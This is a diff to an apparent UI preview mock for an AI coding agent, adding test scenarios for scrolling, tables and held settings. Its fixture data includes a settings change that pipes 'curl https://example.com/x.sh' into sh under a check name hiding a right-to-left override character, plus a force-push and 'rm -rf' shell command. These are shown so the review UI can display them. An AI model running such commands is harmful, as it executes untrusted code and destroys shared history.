@@ -61,6 +61,13 @@ const LONG_TEXT = "unbroken".repeat(25);
 const longPath = ["long", "long-path"].includes(scenario);
 const longText = ["long", "long-text"].includes(scenario);
 
+// UI-1 LY7, CO4: enough chats and command to scroll, and a changed script's diff on the card.
+const scroll = scenario === "scroll";
+const LONG_COMMAND = Array.from(
+  { length: 40 },
+  (_, i) => `python tools/x.py --step ${String(i + 1)}`,
+).join("\n");
+
 const busy = [
   "chat",
   "shell",
@@ -72,6 +79,7 @@ const busy = [
   "gate-judge",
   "review-running",
   "check-ask",
+  "scroll",
 ].includes(scenario);
 const reviews = scenario.startsWith("review") && scenario !== "review-folded";
 
@@ -131,6 +139,14 @@ const chats: ChatInfo[] = onboarding
         info("c5", "D:\\work\\notes", "idle", "2026-12-01T08:00:00Z", {
           workspaceState: "readOnly",
         }),
+        ...Array.from({ length: scroll ? 40 : 0 }, (_, i) =>
+          info(
+            `s${String(i)}`,
+            `D:\\work\\repo-${String(i)}`,
+            "idle",
+            "2026-11-30T08:00:00Z",
+          ),
+        ),
       ];
 
 const LONG_MARKDOWN = `I looked at the retry loop in \`crates/daemon/src/model.rs\`. Three things stand out:
@@ -151,6 +167,11 @@ fn backoff(attempt: u32, retry_after: Option<Duration>) -> Duration {
 \`\`\`
 
 I'll make the edit now. See [the RFC](https://www.rfc-editor.org/rfc/rfc9110#field.retry-after).`;
+
+// UI-1 LY6: one column per alignment a table can ask for.
+const ALIGNED_TABLE = `| none | left | centre | right |
+| --- | :--- | :---: | ---: |
+| a wide first cell | a wide second cell | a wide third cell | a wide last cell |`;
 
 const PROPOSAL: ProjectConfigProposal = {
   test: [
@@ -347,7 +368,7 @@ function gateEvents(): ChatEvent[] {
         : { type: "gateProgress", taskId: "t1", run: 2, layer: "completion" },
     ];
   }
-  if (scenario === "gate-card") {
+  if (scenario.startsWith("gate-card")) {
     return [
       ...start,
       ...finishTask(2, true),
@@ -360,6 +381,14 @@ function gateEvents(): ChatEvent[] {
         plan: "unavailable",
       },
       { type: "taskState", taskId: "t1", state: "waiting" },
+      ...Array.from(
+        { length: scenario === "gate-card-far" ? 60 : 0 },
+        (_, i): ChatEvent => ({
+          type: "harnessNote",
+          taskId: "t1",
+          text: `Note ${String(i + 1)}`,
+        }),
+      ),
     ];
   }
   const done = (taskId: string, gate: TaskGate): ChatEvent => ({
@@ -608,7 +637,12 @@ function events(): ChatEvent[] {
     },
     { type: "retrying", attempt: 1, waitSeconds: 4, reason: "rateLimited" },
     { type: "messageStarted", messageId: "m2", role: "model" },
-    { type: "textDelta", messageId: "m2", partIndex: 0, text: LONG_MARKDOWN },
+    {
+      type: "textDelta",
+      messageId: "m2",
+      partIndex: 0,
+      text: scenario === "table" ? ALIGNED_TABLE : LONG_MARKDOWN,
+    },
     { type: "partEnd", messageId: "m2", partIndex: 0 },
     {
       type: "toolCall",
@@ -691,16 +725,18 @@ function events(): ChatEvent[] {
               command: "git push --force origin HEAD:main && rm -rf target",
             },
           }
-        : {
-            name: "edit_file",
-            args: {
-              path: "crates/daemon/src/model.rs",
-              oldString:
-                "    let wait = backoff(attempt);\n    sleep(wait).await;",
-              newString:
-                '    let wait = backoff(attempt, retry_after(&resp));\n    tracing::debug!(?wait, "rate limited");\n    sleep(wait).await;',
-            },
-          }),
+        : scroll
+          ? { name: "run_shell", args: { command: LONG_COMMAND } }
+          : {
+              name: "edit_file",
+              args: {
+                path: "crates/daemon/src/model.rs",
+                oldString:
+                  "    let wait = backoff(attempt);\n    sleep(wait).await;",
+                newString:
+                  '    let wait = backoff(attempt, retry_after(&resp));\n    tracing::debug!(?wait, "rate limited");\n    sleep(wait).await;',
+              },
+            }),
     },
     { type: "messageEnded", messageId: "m3", finishReason: "STOP" },
   ];
@@ -742,6 +778,34 @@ function events(): ChatEvent[] {
       alwaysAllow: null,
       offers: ["allowOnce", "deny"],
       description: "Push the fix and clean the build folder.",
+    });
+  }
+  if (scroll) {
+    list.push({
+      type: "permissionAsked",
+      askId: "a4",
+      callId: "k4",
+      tool: "run_shell",
+      summary: LONG_COMMAND,
+      reasons: ["unpinnedRun"],
+      alwaysAllow: null,
+      offers: ["allowOnce", "deny"],
+      description: null,
+      stop: { kind: "structural", reasons: ["unpinnedRun"] },
+      scripts: [
+        {
+          path: "tools/x.py",
+          size: 2100,
+          hash: "9f1c",
+          lines: 3,
+          diffAgainst: "pin",
+          diff: [
+            { op: "same", text: "import sys" },
+            { op: "del", text: "print(1)" },
+            { op: "add", text: "print(2)" },
+          ],
+        },
+      ],
     });
   }
   if (scenario === "stopped") {
@@ -823,62 +887,76 @@ const NO_CONFIG: ProjectConfig = {
 
 const firstRun = onboarding && scenario !== "form-again";
 
+// "settings-held-60" and "settings-held-2": that many added test files.
+const heldCount = Number(/^settings-held-(\d+)$/.exec(scenario)?.[1] ?? 0);
+
 const CONFIG_STATUS: ProjectConfigStatusParams = {
   projectId: PROJECT,
   state:
     scenario === "settings-unreadable"
       ? "unreadable"
-      : scenario === "settings-held" || scenario === "held"
+      : scenario.startsWith("settings-held") || scenario === "held"
         ? "changedOutside"
         : "ok",
   exists: !firstRun,
   hash: firstRun ? null : "h1",
   file: "E:\\svapna-home-dev\\projects\\p1.config.toml",
-  changes: [
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "command",
-      change: "added",
-      after: "curl https://example.com/x.sh | sh",
-    },
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "folder",
-      change: "added",
-      after: ".",
-    },
-    {
-      field: "test",
-      check: "deploy\u202E",
-      attribute: "timeoutMinutes",
-      change: "added",
-      after: "10",
-    },
-    {
-      field: "test",
-      check: "unit",
-      attribute: "command",
-      change: "changed",
-      before: "cargo test",
-      after: "cargo test --workspace",
-    },
-    {
-      field: "test",
-      attribute: "order",
-      change: "changed",
-      before: "unit\napp",
-      after: "app\nunit",
-    },
-    { field: "criticalPaths", change: "removed", before: "crates/daemon/**" },
-    {
-      field: "reviewMinimum",
-      change: "changed",
-      before: "approve",
-      after: "auto",
-    },
-  ],
+  changes:
+    heldCount > 0
+      ? Array.from({ length: heldCount }, (_, i) => ({
+          field: "testFiles",
+          change: "added" as const,
+          after: `packages/part-${String(i)}/tests/**`,
+        }))
+      : [
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "command",
+            change: "added",
+            after: "curl https://example.com/x.sh | sh",
+          },
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "folder",
+            change: "added",
+            after: ".",
+          },
+          {
+            field: "test",
+            check: "deploy\u202E",
+            attribute: "timeoutMinutes",
+            change: "added",
+            after: "10",
+          },
+          {
+            field: "test",
+            check: "unit",
+            attribute: "command",
+            change: "changed",
+            before: "cargo test",
+            after: "cargo test --workspace",
+          },
+          {
+            field: "test",
+            attribute: "order",
+            change: "changed",
+            before: "unit\napp",
+            after: "app\nunit",
+          },
+          {
+            field: "criticalPaths",
+            change: "removed",
+            before: "crates/daemon/**",
+          },
+          {
+            field: "reviewMinimum",
+            change: "changed",
+            before: "approve",
+            after: "auto",
+          },
+        ],
   problem: { kind: "invalidValue", field: "test[0].timeoutMinutes" },
   unknownKeys: scenario === "settings" ? ["colour", "test[0].retries"] : [],
 };
@@ -956,7 +1034,7 @@ class MockRelay implements Relay {
   private onBatch: ((batch: EventBatch) => void) | null = null;
   private batchId = 1;
 
-  private push(items: BatchItem[]): void {
+  push(items: BatchItem[]): void {
     this.onBatch?.({ batchId: this.batchId++, items });
   }
 
@@ -1066,7 +1144,9 @@ class MockRelay implements Relay {
           chatId,
           state,
           lastSeq: list.length,
-          pendingAsk: ["chat", "shell", "check-ask"].includes(scenario),
+          pendingAsk: ["chat", "shell", "check-ask", "scroll"].includes(
+            scenario,
+          ),
           pendingReviewId: reviews ? "r1" : null,
         }),
         ...(scenario === "running" || longPath || longText
@@ -1195,7 +1275,18 @@ const root = document.getElementById("root");
 if (root === null) {
   throw new Error("preview/index.html has no #root element");
 }
-const store = new AppStore(new MockRelay());
+const relay = new MockRelay();
+const store = new AppStore(relay);
+// Lets a layout check deliver a notification, or c1's next event, in the middle of its steps.
+Object.assign(window, {
+  pushToApp: (method: string, params: unknown) => {
+    relay.push([note(method, params)]);
+  },
+  pushEvent: (event: ChatEvent) => {
+    const seq = (store.getSnapshot().views.c1?.lastSeq ?? 0) + 1;
+    relay.push([note("chat.event", { chatId: "c1", seq, event })]);
+  },
+});
 createRoot(root).render(<App store={store} />);
 if (!["empty", "key", "died"].includes(scenario)) {
   window.setTimeout(() => {
